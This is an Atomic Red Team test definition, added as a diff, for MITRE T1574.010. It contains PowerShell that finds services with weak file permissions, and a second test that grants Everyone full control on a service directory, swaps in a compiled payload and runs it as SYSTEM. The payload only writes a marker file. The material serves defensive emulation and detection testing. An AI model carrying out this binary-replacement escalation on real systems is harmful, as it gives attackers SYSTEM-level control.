@@ -1,0 +1,177 @@
+attack_technique: T1574.010
+display_name: 'Hijack Execution Flow: Services File Permissions Weakness'
+atomic_tests:
+- name: Enumerate services whose binary or binary directory is writable by low-privilege users
+  description: |
+    Enumerates every installed service, resolves the executable from its binary path, and inspects
+    the discretionary ACL of both the executable and its parent directory for entries that grant
+    write, modify, delete, take-ownership or full-control rights to low-privilege principals
+    (Everyone, BUILTIN\Users, Authenticated Users, INTERACTIVE). This is the reconnaissance step
+    that precedes exploitation of the technique and mirrors the service-file checks performed by
+    PowerUp (Get-ModifiableServiceFile) and SharpUp (ModifiableServiceBinaries). Principals are
+    matched by well-known SID so the test is locale-independent.
+
+    The enumeration itself requires no privilege. The prerequisite plants a marker service whose
+    binary directory grants Everyone full control, so that the test always has at least one finding
+    to report; creating that service requires administrator rights, which is why elevation is
+    required to run the test end to end.
+
+    Upon successful execution, a table of services with a low-privilege-writable binary or binary
+    directory is printed, including the marker service #{service_name} running as LocalSystem, and
+    the total count of such services is written to the output.
+  supported_platforms:
+  - windows
+  input_arguments:
+    service_name:
+      description: Name of the marker service planted by the prerequisite.
+      type: string
+      default: AtomicT1574010Svc
+    service_dir:
+      description: Directory that holds the marker service binary. The prerequisite grants Everyone full control on it.
+      type: path
+      default: C:\AtomicRedTeam-T1574.010
+    binary_name:
+      description: File name of the marker service binary inside #{service_dir}.
+      type: string
+      default: AtomicSvc.exe
+  dependency_executor_name: powershell
+  dependencies:
+  - description: |
+      The marker service #{service_name} must exist and its binary must be present in #{service_dir}.
+    prereq_command: |
+      if ((Get-Service -Name "#{service_name}" -ErrorAction SilentlyContinue) -and (Test-Path -Path "#{service_dir}\#{binary_name}")) {exit 0} else {exit 1}
+    get_prereq_command: |
+      New-Item -ItemType Directory -Path "#{service_dir}" -Force | Out-Null
+      icacls.exe "#{service_dir}" /grant "*S-1-1-0:(OI)(CI)F" | Out-Null
+      $placeholderSource = @'
+      public static class AtomicT1574010Placeholder
+      {
+          public static void Main()
+          {
+              System.Threading.Thread.Sleep(1000);
+          }
+      }
+      '@
+      Add-Type -TypeDefinition $placeholderSource -OutputAssembly "#{service_dir}\#{binary_name}" -OutputType ConsoleApplication
+      sc.exe create "#{service_name}" binPath= "#{service_dir}\#{binary_name}" start= demand DisplayName= "Atomic Red Team T1574.010 marker service" | Out-Null
+  executor:
+    command: |
+      $weakSids = @('S-1-1-0', 'S-1-5-32-545', 'S-1-5-11', 'S-1-5-4')
+      # Write-class rights only. Modify and FullControl ACEs still match because they include WriteData.
+      $writeMask = [int][System.Security.AccessControl.FileSystemRights]'WriteData,AppendData,Delete,DeleteSubdirectoriesAndFiles,ChangePermissions,TakeOwnership'
+      $genericWriteMask = 0x50000000   # GENERIC_WRITE | GENERIC_ALL, seen on some inherited ACEs
+      $findings = foreach ($svc in Get-CimInstance -ClassName Win32_Service) {
+        if (-not $svc.PathName) { continue }
+        if ($svc.PathName -match '^"([^"]+)"') { $exe = $Matches[1] } else { $exe = ($svc.PathName -split ' ')[0] }
+        if (-not (Test-Path -LiteralPath $exe -PathType Leaf)) { continue }
+        foreach ($target in @($exe, (Split-Path -Path $exe -Parent))) {
+          try { $acl = Get-Acl -LiteralPath $target -ErrorAction Stop } catch { continue }
+          foreach ($ace in $acl.Access) {
+            if ($ace.AccessControlType -ne 'Allow') { continue }
+            try { $sid = $ace.IdentityReference.Translate([System.Security.Principal.SecurityIdentifier]).Value } catch { continue }
+            $rights = [int]$ace.FileSystemRights
+            if (($weakSids -contains $sid) -and ((($rights -band $writeMask) -ne 0) -or (($rights -band $genericWriteMask) -ne 0))) {
+              $label = if (($rights -band $genericWriteMask) -ne 0) { 'GenericWrite (inherited)' } else { [string]$ace.FileSystemRights }
+              [pscustomobject]@{ Service = $svc.Name; RunsAs = $svc.StartName; WritablePath = $target; Principal = $ace.IdentityReference.Value; Rights = $label }
+            }
+          }
+        }
+      }
+      $findings | Sort-Object -Property Service, WritablePath, Principal -Unique | Format-Table -AutoSize | Out-String -Width 220 | Write-Host
+      Write-Host "Services with a binary or binary directory writable by low-privilege principals: $(@($findings | Select-Object -ExpandProperty Service -Unique).Count)"
+    cleanup_command: |
+      sc.exe stop "#{service_name}" 2>&1 | Out-Null
+      sc.exe delete "#{service_name}" 2>&1 | Out-Null
+      Remove-Item -Path "#{service_dir}" -Recurse -Force -ErrorAction Ignore
+    name: powershell
+    elevation_required: true
+- name: Replace a service binary via weak directory permissions and execute as SYSTEM
+  description: |
+    Exploits weak file-system permissions on a service's binary directory to hijack the service.
+    The prerequisite plants a marker service running as LocalSystem whose executable lives in a
+    directory that grants Everyone full control. The test compiles a small payload executable from
+    source with Add-Type (no pre-built binary is downloaded), overwrites the service binary with it
+    using only the directory's weak ACL, and starts the service. The Service Control Manager then
+    launches the attacker-supplied binary as LocalSystem.
+
+    The payload writes the identity it runs as to a marker file next to the binary and exits. Because
+    it never reports to the SCM, Windows logs a service start failure (System event 7000/7034) a
+    moment after the payload has already executed; this is expected and is itself a useful
+    observable for this technique, since legitimate service binaries do not behave this way.
+
+    Upon successful execution, the directory ACL showing the weak permission is printed, followed by
+    the marker file contents: "Replaced service binary executed as NT AUTHORITY\SYSTEM". The test
+    fails if the marker file is not created.
+  supported_platforms:
+  - windows
+  input_arguments:
+    service_name:
+      description: Name of the marker service planted by the prerequisite.
+      type: string
+      default: AtomicT1574010Svc
+    service_dir:
+      description: Directory that holds the marker service binary. The prerequisite grants Everyone full control on it.
+      type: path
+      default: C:\AtomicRedTeam-T1574.010
+    binary_name:
+      description: File name of the marker service binary inside #{service_dir}, which the test overwrites.
+      type: string
+      default: AtomicSvc.exe
+  dependency_executor_name: powershell
+  dependencies:
+  - description: |
+      The marker service #{service_name} must exist and its binary must be present in #{service_dir}.
+    prereq_command: |
+      if ((Get-Service -Name "#{service_name}" -ErrorAction SilentlyContinue) -and (Test-Path -Path "#{service_dir}\#{binary_name}")) {exit 0} else {exit 1}
+    get_prereq_command: |
+      New-Item -ItemType Directory -Path "#{service_dir}" -Force | Out-Null
+      icacls.exe "#{service_dir}" /grant "*S-1-1-0:(OI)(CI)F" | Out-Null
+      $placeholderSource = @'
+      public static class AtomicT1574010Placeholder
+      {
+          public static void Main()
+          {
+              System.Threading.Thread.Sleep(1000);
+          }
+      }
+      '@
+      Add-Type -TypeDefinition $placeholderSource -OutputAssembly "#{service_dir}\#{binary_name}" -OutputType ConsoleApplication
+      sc.exe create "#{service_name}" binPath= "#{service_dir}\#{binary_name}" start= demand DisplayName= "Atomic Red Team T1574.010 marker service" | Out-Null
+  executor:
+    command: |
+      Write-Host "ACL on #{service_dir}:"
+      icacls.exe "#{service_dir}" | Out-String | Write-Host
+      $marker = "#{service_dir}\T1574.010-executed.txt"
+      Remove-Item -Path $marker -Force -ErrorAction Ignore
+      $payloadSource = @'
+      using System;
+      using System.IO;
+      using System.Security.Principal;
+      public static class AtomicT1574010Payload
+      {
+          public static void Main()
+          {
+              string marker = Path.Combine(AppDomain.CurrentDomain.BaseDirectory, "T1574.010-executed.txt");
+              File.WriteAllText(marker, "Replaced service binary executed as " + WindowsIdentity.GetCurrent().Name + " at " + DateTime.Now.ToString("u"));
+          }
+      }
+      '@
+      $payload = "$env:TEMP\AtomicT1574010Payload.exe"
+      Add-Type -TypeDefinition $payloadSource -OutputAssembly $payload -OutputType ConsoleApplication
+      Copy-Item -Path $payload -Destination "#{service_dir}\#{binary_name}" -Force
+      Write-Host "Overwrote #{service_dir}\#{binary_name} with the payload; starting #{service_name}"
+      sc.exe start "#{service_name}" | Out-Null
+      Start-Sleep -Seconds 5
+      if (Test-Path -Path $marker) {
+        Write-Host (Get-Content -Path $marker)
+      } else {
+        Write-Host "Marker file not found - the replaced service binary did not execute"
+        exit 1
+      }
+    cleanup_command: |
+      sc.exe stop "#{service_name}" 2>&1 | Out-Null
+      sc.exe delete "#{service_name}" 2>&1 | Out-Null
+      Remove-Item -Path "#{service_dir}" -Recurse -Force -ErrorAction Ignore
+      Remove-Item -Path "$env:TEMP\AtomicT1574010Payload.exe" -Force -ErrorAction Ignore
+    name: powershell
+    elevation_required: true
